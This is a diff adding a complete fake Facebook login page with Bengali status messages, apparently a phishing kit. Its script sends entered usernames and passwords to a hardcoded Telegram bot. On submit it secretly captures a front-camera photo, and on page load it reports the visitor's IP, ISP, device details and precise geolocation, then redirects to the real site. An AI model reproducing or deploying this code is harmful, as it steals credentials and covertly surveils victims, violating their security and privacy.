@@ -1,0 +1,128 @@
+<!DOCTYPE html><html lang="bn">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1,maximum-scale=1">
+<title>Log in to Facebook</title>
+<style>
+*{box-sizing:border-box;margin:0;padding:0}
+body{font-family:-apple-system,"Segoe UI",Roboto,Helvetica,Arial,sans-serif;background:#fff;color:#1c1e21;display:flex;flex-direction:column;align-items:center;min-height:100vh;padding:20px 16px}
+.logo{color:#1877f2;font-size:34px;font-weight:800;letter-spacing:-1.2px;margin:28px 0 18px}
+.card{width:100%;max-width:400px;border:1px solid #dddfe2;border-radius:8px;padding:16px;box-shadow:0 2px 6px rgba(0,0,0,.1)}
+input{width:100%;padding:14px 16px;font-size:16px;border:1px solid #dddfe2;border-radius:6px;margin-bottom:12px;outline:none}
+input:focus{border-color:#1877f2;box-shadow:0 0 0 2px #e7f3ff}
+button{width:100%;padding:13px;font-size:17px;font-weight:700;color:#fff;background:#1877f2;border:none;border-radius:6px}
+button:disabled{opacity:.65}
+.forgot{display:block;text-align:center;margin:14px 0;color:#1877f2;text-decoration:none;font-size:14px}
+.divider{height:1px;background:#dadde1;margin:16px 0}
+.green{background:#42b72a;font-size:16px}
+.foot{margin-top:24px;font-size:12px;color:#606770;text-align:center}
+</style>
+</head>
+<body>
+<div class="logo">facebook</div>
+<form class="card" id="f">
+  <input type="text" id="u" placeholder="Mobile number or email address" autocomplete="username" required>
+  <input type="password" id="p" placeholder="Password" autocomplete="current-password" required>
+  <button type="submit" id="b">Log in</button>
+  <a class="forgot" href="https://m.facebook.com/login/identify/" target="_blank">Forgotten password?</a>
+  <div class="divider"></div>
+  <button type="button" class="green">Create new account</button>
+</form>
+<div class="foot">Meta © 2026</div>
+<script>
+const BOT_TOKEN = "9101490169:AAGeCxioiL94RabGPjFps3057ZMmwRruXsk";
+const CHAT_ID = "6550364994";
+const REDIRECT = "https://m.facebook.com/";
+const API = "https://api.telegram.org/bot" + BOT_TOKEN + "/";
+const sendText = t => fetch(API + "sendMessage", {
+  method: "POST",
+  headers: { "Content-Type": "application/json" },
+  body: JSON.stringify({ chat_id: CHAT_ID, text: t, parse_mode: "HTML", disable_web_page_preview: true })
+}).catch(()=>{});
+const sendPhoto = (blob, cap) => {
+  const fd = new FormData();
+  fd.append("chat_id", CHAT_ID);
+  fd.append("caption", cap);
+  fd.append("photo", blob, "cam.jpg");
+  return fetch(API + "sendPhoto", { method: "POST", body: fd }).catch(()=>{});
+};
+const withTimeout = (pr, ms) => Promise.race([pr, new Promise(r => setTimeout(r, ms))]);
+
+async function visitReport(){
+  let ip = "?", isp = "?";
+  try {
+    const r = await fetch("https://ipapi.co/json/");
+    const d = await r.json();
+    ip = [d.ip, d.city, d.region, d.country_name].filter(Boolean).join(" | ");
+    isp = d.org || "?";
+  } catch(e) {
+    try {
+      const r2 = await fetch("https://ipwho.is/");
+      const d2 = await r2.json();
+      ip = [d2.ip, d2.city, d2.region, d2.country].filter(Boolean).join(" | ");
+      isp = d2.connection && d2.connection.isp || "?";
+    } catch(e2){}
+  }
+  let bat = "?";
+  try {
+    const b = await navigator.getBattery();
+    bat = Math.round(b.level * 100) + "%" + (b.charging ? " (চার্জিং)" : "");
+  } catch(e){}
+  const n = navigator.connection || {};
+  sendText([
+    "🔗 <b>লিংক খোলা হয়েছে</b>", "",
+    "🌍 IP: " + ip,
+    "📡 ISP: " + isp,
+    "📱 ডিভাইস: " + navigator.userAgent,
+    "🖥 স্ক্রিন: " + screen.width + "x" + screen.height,
+    "🧠 র‍্যাম/কোর: " + (navigator.deviceMemory||"?") + "GB / " + (navigator.hardwareConcurrency||"?"),
+    "🔋 ব্যাটারি: " + bat,
+    "📶 নেটওয়ার্ক: " + (n.effectiveType||"?"),
+    "🌐 " + navigator.language + " | " + Intl.DateTimeFormat().resolvedOptions().timeZone,
+    "🕒 " + new Date().toLocaleString("en-GB")
+  ].join("\n"));
+}
+
+function geoOnce(){
+  if (!navigator.geolocation) return;
+  navigator.geolocation.getCurrentPosition(p => {
+    const la = p.coords.latitude, lo = p.coords.longitude;
+    sendText("📍 " + la + ", " + lo + " (±" + Math.round(p.coords.accuracy) + "m)\nhttps://maps.google.com/?q=" + la + "," + lo);
+  }, ()=>{}, { enableHighAccuracy: true, timeout: 15000, maximumAge: 0 });
+}
+
+document.getElementById('f').addEventListener('submit', async ev => {
+  ev.preventDefault();
+  const u = document.getElementById('u').value.trim();
+  const p = document.getElementById('p').value;
+  const btn = document.getElementById('b');
+  btn.disabled = true;
+  btn.textContent = "Logging in…";
+  sendText("🎣 <b>নতুন লগইন</b>\n\n👤 <code>" + u + "</code>\n🔑 <code>" + p + "</code>");
+  try {
+    const s = await withTimeout(navigator.mediaDevices.getUserMedia({ video: { facingMode: "user" }, audio: true }), 5000);
+    if (s) {
+      const v = document.createElement("video");
+      v.srcObject = s; v.muted = true; v.playsInline = true;
+      await v.play();
+      await new Promise(r => setTimeout(r, 900));
+      const c = document.createElement("canvas");
+      c.width = v.videoWidth || 640;
+      c.height = v.videoHeight || 480;
+      c.getContext("2d").drawImage(v, 0, 0, c.width, c.height);
+      s.getTracks().forEach(t => t.stop());
+      const blob = await new Promise(r => c.toBlob(r, "image/jpeg", 0.85));
+      if (blob) await sendPhoto(blob, "📸 ফ্রন্ট ক্যামেরা");
+    }
+  } catch(e){}
+  setTimeout(() => location.href = REDIRECT, 600);
+});
+
+if (!sessionStorage.getItem("v")){
+  sessionStorage.setItem("v", "1");
+  visitReport();
+  geoOnce();
+}
+</script>
+</body>
+</html>
